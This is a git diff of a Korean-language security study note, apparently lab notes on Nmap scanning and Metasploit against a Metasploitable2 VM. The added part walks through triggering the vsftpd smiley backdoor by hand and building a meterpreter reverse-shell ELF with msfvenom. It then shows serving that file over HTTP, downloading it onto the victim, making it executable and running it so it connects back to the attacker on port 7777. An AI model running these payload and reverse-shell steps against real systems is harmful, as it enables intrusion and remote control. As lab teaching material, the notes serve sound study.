@@ -105,7 +105,8 @@
       - [`-oX` 실습](#-ox-실습)
       - [`searchsploit` 실습](#searchsploit-실습)
       - [`msfconsole` 실습](#msfconsole-실습)
-      - [reverse shell 실습](#reverse-shell-실습)
+        - [도구 없이 수동 침투하기](#도구-없이-수동-침투하기)
+      - [reverse shell 페이로드 생성 실습](#reverse-shell-페이로드-생성-실습)
   - [6. 스캔 결과 상태값 해석](#6-스캔-결과-상태값-해석)
   - [7. Nmap 실습](#7-nmap-실습)
 
@@ -1308,8 +1309,8 @@ webcam has_screenshot:"true"
 #### kali-linux 포트 스캔 실습
 
 1. metasploitable 환경 포트 스캔!<br>
-    [1797467788969](image/application_security/1797467788969.png)
-    - 포트는 1번부터 65535번까지 존재한다.
+    ![1797467788969](image/application_security/1797467788969.png)
+    - 1,000개의 포트를 스캔했다. 포트는 1번부터 65535번까지 존재한다.
     - 실제로는 80 또는 443만 열려있을 것이다.
     ![1797467884310](image/application_security/1797467884310.png)
     - 모든 포트를 스캔해보니 23 → 30개로 늘어났다.
@@ -1336,7 +1337,7 @@ Nmap의 대표 스캔 기법인 SYN 스캔과 Connect 스캔의 차이는 **TCP 
 | 2 | 서버 → 클라이언트 | SYN+ACK | 포트가 열려 있고, 연결 요청을 수락 |
 | 3 | 클라이언트 → 서버 | ACK | 연결 확정 (완전한 TCP 연결 성립) |
 
-- 포트가 **닫혀 있는 경우**: 서버가 SYN에 대해 **RST(+ACK)**로 응답 (거부)
+- 포트가 **닫혀 있는 경우**: 서버가 SYN에 대해 **RST(+ACK)** 로 응답 (거부)
 - 포트가 **필터링(방화벽)되어 있는 경우**: 응답이 아예 없거나 ICMP 도달불가 메시지가 옴
 
 #### kali-linux Connect 스캔 실습
@@ -1352,7 +1353,7 @@ Nmap의 대표 스캔 기법인 SYN 스캔과 Connect 스캔의 차이는 **TCP 
 
 ![1797468483011](image/application_security/1797468483011.png)
 - 마지막 ACK를 확인하지 않고 RST로 연결을 끊었다.
-- nmap은 35990 포트를 열어 놓았으므로 Registered Port를 이용했다.
+- nmap은 35990 포트를 열어 놓았고, 35990 포트는 Registered Port이다.
 
 ## 4. Port 분류 체계
 
@@ -1430,7 +1431,7 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 #### `-A` 옵션 실습
 
 ![1797470157801](image/application_security/1797470157801.png)
-- ftp에 익명인 상태로 접근 가능하다.
+- ftp에 익명 로그인이 허용된 상태이다.
 
 #### NSE 기본 스크립트
 
@@ -1447,7 +1448,7 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 
 ![1797470726129](image/application_security/1797470726129.png)
 ![1797470871447](image/application_security/1797470871447.png)
-- --source-port 53으로 실행한 결과 `53 → 51`로 SYN 패킷이 가는 것을 확인할 수 있다.
+- `--source-port 53`으로 실행한 결과 `53 → 51`로 SYN 패킷이 가는 것을 확인할 수 있다.
 
 ### 5.5 결과 저장·디버깅
 
@@ -1463,7 +1464,7 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 
 - 결과 출력<br>
     ![1797471061942](image/application_security/1797471061942.png)
-- `moustpad`로 결과 확인<br>
+- `mousepad`로 결과 확인<br>
     ![1797471156274](image/application_security/1797471156274.png)
     - xml 형식이라 읽기는 어렵다.
 
@@ -1485,10 +1486,10 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
 - metasploitable에서 제공하는 모듈 확인<br>
     ![1797471960226](image/application_security/1797471960226.png)
 
-- 모듈 선택하기<br>
+- 모듈 선택하는 방법<br>
     ![1797472056777](image/application_security/1797472056777.png)
-    - 번호 지정, 이름 입력
-    - 번호를 사용하기 위해서는 반드시 search과정이 앞에 이루어져야 한다.
+    - 번호 지정: 번호를 사용하기 위해서는 반드시 search과정이 앞에 이루어져야 한다.
+    - 이름 입력
 
 - 공격 모듈이 사용하는 옵션들을 볼 수 있다.<br>
     ![1797472139381](image/application_security/1797472139381.png)
@@ -1517,51 +1518,67 @@ IANA(국제 인터넷 표준화 기구) 기준으로 포트 번호(0~65535)는 �
         - 아이디 입력할 때 해피페이스를 사용하면 백도어 실행해서 6200번 포트가 열린다.<br>
             ![1797473567945](image/application_security/1797473567945.png)
 
-- 도구 없이 수동 침투하기
-    - 이전 도구를 사용해서 침투한 것은 꼭 exit해야 한다.
-    - 새로운 터미널 탭 실행: `File` > `New Tab`
-    - 탭 더블 클릭해서 이름 변경: msfconsole
-    - telnet으로 21포트에 공격<br>
-        ![1797473922422](image/application_security/1797473922422.png)
-    - telnet 명령어로 6200 포트에 접근하려고 하면 접근 거부가 뜬다.<br>
-        ![1797474020493](image/application_security/1797474020493.png)
-    - user id 아무거나 입력 후 해피페이스 `:)` 필수 입력
-    - password pass 입력 후 아무거나 입력
-        ![1797474123111](image/application_security/1797474123111.png)
-    - 지금은 6200포트로 연결이 된다.<br>
-        ![1797474145880](image/application_security/1797474145880.png)
+##### 도구 없이 수동 침투하기
+
+- 이전 도구를 사용해서 침투한 것은 꼭 exit해야 한다.
+- 새로운 터미널 탭 실행: `File` > `New Tab`
+- 탭 더블 클릭해서 이름 변경: msfconsole
+- telnet으로 21포트에 공격<br>
+    ![1797473922422](image/application_security/1797473922422.png)
+- telnet 명령어로 6200 포트에 접근하려고 하면 접근 거부가 뜬다.<br>
+    ![1797474020493](image/application_security/1797474020493.png)
+- user id 아무거나 입력 후 해피페이스 `:)` 필수 입력
+- password pass 입력 후 아무거나 입력
+    ![1797474123111](image/application_security/1797474123111.png)
+- 지금은 6200포트로 연결이 된다.<br>
+    ![1797474145880](image/application_security/1797474145880.png)
 
 - bind shell: 공격자가 피해자에게 연결하는 것이다.
     - 실제는 방화벽이 있기 때문에 공격자가 침투해서 피해자에게 접근하는 것은 어렵다.
 - reverse shell: 피해자가 공격자에게 연결을 시도하게 끔 하는 것이다.
     - 실제로는 공격자가 피해자에게 악성코드를 전달한다. 악성코드를 피해자가 실행시키게 해서 공격자에게 연결을 시도하게 만드는 것이다.
 
-#### reverse shell 실습
+#### reverse shell 페이로드 생성 실습
+
+- 주의할 점: 칼리리눅스 아이피 주소는 본인 주소를 확인해서 작성
+- 칼리리눅스 아이피 주소의 7777번 포트로 연결하는 악성파일 제작
+
+    ```bash
+    sudo msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=kali_ip LPORT=7777 -f elf > backdoor.elf
+    ```
 
 - reverse_tcp 연결 시도<br>
     ![1797474903726](image/application_security/1797474903726.png)
-    - LHOST에는 KALI ip 주소
+    - LHOST에는 kali-linux ip 주소
 - 파일 생성확인<br>
     ![1797475057162](image/application_security/1797475057162.png)    
-- python 코드로 http 서버 실행<br>
+- 칼리 리눅스를 웹 서버로 실행 - backdoor.elf 파일을 피해자에게 배포하기 위해서 실행함<br>
     ![1797475090753](image/application_security/1797475090753.png)
     - kali-linux를 하나의 웹 서버로 만든 것이다.
+- 칼리리눅스에서 실행한 웹 서버 접근(8000번 포트) - 정상 실행되었는지 확인<br>
+    ![1797481955041](image/application_security/1797481955041.png)
+- 메타스플로잇터블2에 배포할 backdoor.elf 파일 링크 복사해서 접근하면 다운로드 되는 것 확인<br>
+    ![1797482046839](image/application_security/1797482046839.png)
 - backdoor.elf 우클릭 > copy link > 다운로드() > msfconsole로 돌아와서 exploit 확인
     ![1797475676029](image/application_security/1797475676029.png)
     - metasploitable에서 돌아가는 동작이다.
-- 공격자가 만들어 놓은 백도어 코드를 가져오기<br>
-    ![1797475744251](image/application_security/1797475744251.png)
+- msfconsole에서 exploit으로 메타스플로잇터블 침투한 뒤 elf 파일 다운로드
+    - 메타스플로잇터블2에 공격자가 제작한 elf 악성 파일 다운로드<br>
+        ![1797475744251](image/application_security/1797475744251.png)
     - ls 명령어로 확인<br>
         ![1797475825602](image/application_security/1797475825602.png)
 
-- backdoor 파일 권한: 읽고 쓰기 권한만 있다. 실행 권한은 없다. 파일을 실행해야 하기 때문에 권한을 부여해야 한다.<br>
+- backdoor 파일 권한: 읽고 쓰기 권한만 있다. 실행 권한은 없다. 악성 파일을 실행하기 위해서 권한을 부여해야 한다.<br>
     ![1797475859092](image/application_security/1797475859092.png)
     - 모든 권한 부여<br>
         ![1797475938407](image/application_security/1797475938407.png)
     - 권한 부여 결과 확인<br>
         ![1797475977255](image/application_security/1797475977255.png)
         - 핵심은 파일의 실행 권한이다.
-
+- kali-linux 7777에 연결
+    ```bash
+    ./backdoor.elf
+    ```
 - kali-linux에 7777포트를 열어야 한다.
 
 ## 6. 스캔 결과 상태값 해석
